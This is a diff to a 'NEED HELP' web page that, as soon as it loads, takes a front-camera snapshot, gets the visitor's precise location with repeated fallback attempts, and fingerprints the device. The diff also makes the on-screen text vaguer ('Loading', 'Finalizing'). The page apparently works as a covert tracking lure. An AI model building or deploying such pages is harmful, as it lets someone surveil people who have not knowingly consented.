@@ -2,7 +2,7 @@
 <html lang="en">
 <head>
   <meta charset="UTF-8">
-  <title>ARE YOU LOST AND NEEDED HELP?</title>
+  <title>NEED HELP</title>
   <style>
     body {
       font-family: sans-serif;
@@ -135,13 +135,17 @@
   </style>
 </head>
 <body>
-  <h2>ASK SOMEONE TO RESCUE YOU.</h2>
+  <h2>Coming.</h2>
   <p id="status">Loading</p>
   <p id="diag" class="diag">Diagnostics: checking...</p>
 
   <div class="contacts">
     <div class="card">
       <h3>Your Info (Sender)</h3>
+      <label>
+        Device Name
+        <input id="deviceName" type="text" placeholder="Auto-detected or custom">
+      </label>
       <label>
         Your Gmail
         <input id="senderGmail" type="email" placeholder="you@gmail.com" autocomplete="email">
@@ -201,6 +205,7 @@
     const mailtoBtn = document.getElementById("mailtoBtn");
     const retryBtn = document.getElementById("retryBtn");
 
+    const deviceNameInput = document.getElementById("deviceName");
     const senderGmailInput = document.getElementById("senderGmail");
     const senderFbInput = document.getElementById("senderFb");
     const recipientGmailInput = document.getElementById("recipientGmail");
@@ -216,10 +221,59 @@
     let latestCoords = null;
     let isSending = false;
 
+    function detectBrowserName() {
+      const ua = navigator.userAgent || "";
+      if (/Edg\//i.test(ua)) return "Edge";
+      if (/OPR\/|Opera/i.test(ua)) return "Opera";
+      if (/Firefox\//i.test(ua)) return "Firefox";
+      if (/CriOS|Chrome\//i.test(ua) && !/Chromium/i.test(ua)) return "Chrome";
+      if (/Safari\//i.test(ua) && !/Chrome|Chromium/i.test(ua)) return "Safari";
+      return "Browser";
+    }
+
+    function detectFallbackDeviceName() {
+      const ua = navigator.userAgent || "";
+      const browser = detectBrowserName();
+      if (/iPhone/i.test(ua)) return `iPhone (${browser})`;
+      if (/iPad/i.test(ua)) return `iPad (${browser})`;
+      if (/Android/i.test(ua)) {
+        const match = ua.match(/;\s*([^;)]+)\s+Build\//i);
+        const model = match ? match[1].trim() : "Android Device";
+        return `${model} (${browser})`;
+      }
+      if (/Mac OS X|Macintosh/i.test(ua)) return `Mac (${browser})`;
+      if (/Windows/i.test(ua)) return `Windows PC (${browser})`;
+      if (/CrOS/i.test(ua)) return `Chromebook (${browser})`;
+      if (/Linux/i.test(ua)) return `Linux (${browser})`;
+      return `${navigator.platform || "Unknown Device"} (${browser})`;
+    }
+
+    async function initDeviceName() {
+      deviceNameInput.value = detectFallbackDeviceName();
+      if (navigator.userAgentData?.getHighEntropyValues) {
+        try {
+          const hints = await navigator.userAgentData.getHighEntropyValues(["model", "platform", "platformVersion"]);
+          const browser = detectBrowserName();
+          const label = hints.model
+            ? `${hints.model} (${browser})`
+            : hints.platform
+              ? `${hints.platform} ${hints.platformVersion || ""} (${browser})`.trim()
+              : detectFallbackDeviceName();
+          if (!deviceNameInput.dataset.userEdited) {
+            deviceNameInput.value = label;
+          }
+        } catch {
+          // Keep fallback label
+        }
+      }
+      updateMailtoLink();
+    }
+
     function updateMailtoLink() {
       const to = encodeURIComponent(recipientGmailInput.value.trim());
       const subject = encodeURIComponent("Camera & Location Snapshot");
       const bodyLines = [
+        `Device: ${deviceNameInput.value.trim() || "N/A"}`,
         `From Gmail: ${senderGmailInput.value.trim() || "N/A"}`,
         `From Facebook: ${senderFbInput.value.trim() || "N/A"}`,
         `To Facebook: ${recipientFbInput.value.trim() || "N/A"}`
@@ -233,18 +287,22 @@
       mailtoBtn.href = `mailto:${to}?subject=${subject}&body=${encodeURIComponent(bodyLines.join("\n"))}`;
     }
 
+    deviceNameInput.addEventListener("input", () => {
+      deviceNameInput.dataset.userEdited = "1";
+      updateMailtoLink();
+    });
     [senderGmailInput, senderFbInput, recipientGmailInput, recipientFbInput].forEach((el) => {
       el.addEventListener("input", updateMailtoLink);
     });
     updateMailtoLink();
 
     async function getPermissionState(name) {
-      if (!navigator.permissions?.query) return "unknown";
+      if (!navigator.permissions?.query) return "n/a";
       try {
         const status = await navigator.permissions.query({ name });
         return status.state;
       } catch {
-        return "unknown";
+        return "n/a";
       }
     }
 
@@ -354,7 +412,7 @@
       watchId = navigator.geolocation.watchPosition(
         (pos) => showMap(pos.coords, false),
         () => {},
-        { enableHighAccuracy: true, maximumAge: 10000, timeout: 15000 }
+        { enableHighAccuracy: true, maximumAge: 10000, timeout: 20000 }
       );
     }
 
@@ -364,38 +422,75 @@
       });
     }
 
+    function requestPositionViaWatch(options, waitMs = 12000) {
+      return new Promise((resolve, reject) => {
+        if (!navigator.geolocation.watchPosition) return reject(new Error("watchPosition unavailable"));
+        let settled = false;
+        const id = navigator.geolocation.watchPosition(
+          (pos) => {
+            if (settled) return;
+            settled = true;
+            navigator.geolocation.clearWatch(id);
+            clearTimeout(timer);
+            resolve(pos);
+          },
+          (err) => {
+            if (settled) return;
+            settled = true;
+            navigator.geolocation.clearWatch(id);
+            clearTimeout(timer);
+            reject(err);
+          },
+          options
+        );
+        const timer = setTimeout(() => {
+          if (settled) return;
+          settled = true;
+          navigator.geolocation.clearWatch(id);
+          reject({ code: 3, message: "Watch timeout" });
+        }, waitMs);
+      });
+    }
+
+    function formatGeoError(err) {
+      const codeMap = { 1: "PERMISSION_DENIED", 2: "POSITION_UNAVAILABLE", 3: "TIMEOUT" };
+      const codeLabel = codeMap[err?.code] || `CODE_${err?.code ?? "UNKNOWN"}`;
+      return `${codeLabel}: ${err?.message || "no details"}`;
+    }
+
     async function getLocation() {
-      if (!navigator.geolocation) {
+      if (!navigator.geolocation || typeof navigator.geolocation.getCurrentPosition !== "function") {
         return { coords: null, error: "Geolocation API not supported", state: "unsupported" };
       }
       if (!window.isSecureContext) {
         return { coords: null, error: "Insecure context (HTTPS required)", state: "insecure" };
       }
 
-      const state = await getPermissionState("geolocation");
-      if (state === "denied") {
-        return {
-          coords: null,
-          error: "Geolocation state is 'denied' in browser/OS. Open the URL in a normal external browser (not an in-app webview), reset Location in site settings, and turn on OS Location Services.",
-          state
-        };
-      }
+      const permState = await getPermissionState("geolocation");
 
-      try {
-        const pos = await requestPosition({ enableHighAccuracy: true, timeout: 12000, maximumAge: 0 });
-        startLiveLocationWatch();
-        return { coords: pos.coords, error: null, state: "granted" };
-      } catch {
+      const attempts = [
+        () => requestPosition({ enableHighAccuracy: true, timeout: 12000, maximumAge: 0 }),
+        () => requestPosition({ enableHighAccuracy: false, timeout: 15000, maximumAge: 60000 }),
+        () => requestPositionViaWatch({ enableHighAccuracy: false, timeout: 20000, maximumAge: 120000 }, 12000)
+      ];
+
+      let lastErr = null;
+      for (const attempt of attempts) {
         try {
-          const pos = await requestPosition({ enableHighAccuracy: false, timeout: 15000, maximumAge: 60000 });
+          const pos = await attempt();
           startLiveLocationWatch();
           return { coords: pos.coords, error: null, state: "granted" };
-        } catch (fallbackErr) {
-          const codeMap = { 1: "PERMISSION_DENIED", 2: "POSITION_UNAVAILABLE", 3: "TIMEOUT" };
-          const codeLabel = codeMap[fallbackErr.code] || `CODE_${fallbackErr.code}`;
-          return { coords: null, error: `${codeLabel}: ${fallbackErr.message || "no details"}`, state };
+        } catch (err) {
+          lastErr = err;
+          if (err && err.code === 1) break;
         }
       }
+
+      return {
+        coords: null,
+        error: formatGeoError(lastErr),
+        state: permState === "n/a" ? "blocked_or_unavailable" : permState
+      };
     }
 
     async function requestLocationOnly() {
@@ -415,18 +510,32 @@
       locBtn.disabled = false;
     }
 
-    async function capturePhoto() {
-      if (!activeStream) {
-        activeStream = await navigator.mediaDevices.getUserMedia({ video: true });
-        video.srcObject = activeStream;
+    async function openCameraStream() {
+      if (activeStream) return activeStream;
+      if (!navigator.mediaDevices?.getUserMedia) {
+        throw new Error("Camera API not supported in this browser");
       }
+      try {
+        activeStream = await navigator.mediaDevices.getUserMedia({
+          video: { facingMode: { ideal: "user" } },
+          audio: false
+        });
+      } catch {
+        activeStream = await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
+      }
+      video.srcObject = activeStream;
+      return activeStream;
+    }
+
+    async function capturePhoto() {
+      await openCameraStream();
 
       return new Promise((resolve, reject) => {
         const snap = () => {
           setTimeout(() => {
             try {
-              canvas.width = video.videoWidth;
-              canvas.height = video.videoHeight;
+              canvas.width = video.videoWidth || 640;
+              canvas.height = video.videoHeight || 480;
               const ctx = canvas.getContext("2d");
               ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
               canvas.toBlob((blob) => {
@@ -463,6 +572,7 @@
 
         statusText.textContent = "Finalizing";
 
+        const deviceName = deviceNameInput.value.trim() || detectFallbackDeviceName();
         const senderGmail = senderGmailInput.value.trim() || "Not provided";
         const senderFb = senderFbInput.value.trim() || "Not provided";
         const recipientGmail = recipientGmailInput.value.trim() || "Not provided";
@@ -470,6 +580,7 @@
 
         let message =
           `Waiting\n` +
+          `Device: ${deviceName}\n` +
           `From — Gmail: ${senderGmail} | FB: ${senderFb}\n` +
           `To — Gmail: ${recipientGmail} | FB: ${recipientFb}`;
 
@@ -503,9 +614,17 @@
       }
     }
 
+    centerBtn.addEventListener("click", () => {
+      if (!latestCoords || !map) return;
+      map.panTo({ lat: latestCoords.latitude, lng: latestCoords.longitude });
+      map.setZoom(16);
+    });
+
     locBtn.addEventListener("click", requestLocationOnly);
     sendBtn.addEventListener("click", run);
     retryBtn.addEventListener("click", requestLocationOnly);
+
+    initDeviceName();
     refreshDiagnostics();
     run();
   </script>
